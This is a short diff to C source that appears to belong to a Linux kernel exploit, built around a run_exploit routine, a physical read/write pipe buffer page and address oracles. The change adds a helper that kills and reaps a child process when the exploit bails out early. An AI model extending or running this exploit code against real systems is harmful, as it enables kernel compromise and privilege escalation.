@@ -235,6 +235,14 @@ static int verify_fops_data_alias_before_production(void) {
 }
 #endif
 
+static void reap_pipe_prepare_child(void) {
+  if (pipe_prepare_child > 0) {
+    SYSCHK(kill(pipe_prepare_child, SIGKILL));
+    SYSCHK(waitpid(pipe_prepare_child, NULL, 0));
+    pipe_prepare_child = -1;
+  }
+}
+
 int run_exploit(int argc, char **argv) {
   (void)argc;
   (void)argv;
@@ -291,6 +299,7 @@ int run_exploit(int argc, char **argv) {
   pipebuf_page_base = prepare_pipe_buffer_page();
   pr_info("fresh physrw pipe page=%016zx\n", pipebuf_page_base);
   if (!is_direct_ptr(pipebuf_page_base)) {
+    reap_pipe_prepare_child();
     return 1;
   }
 #endif
@@ -306,6 +315,7 @@ int run_exploit(int argc, char **argv) {
 
 #if defined(PHYS_P0_ORACLE) && PHYS_P0_ORACLE
   if (!page_base) {
+    reap_pipe_prepare_child();
     return 1;
   }
 #if defined(PHYS_VIRTUAL_BASE_ORACLE) && PHYS_VIRTUAL_BASE_ORACLE
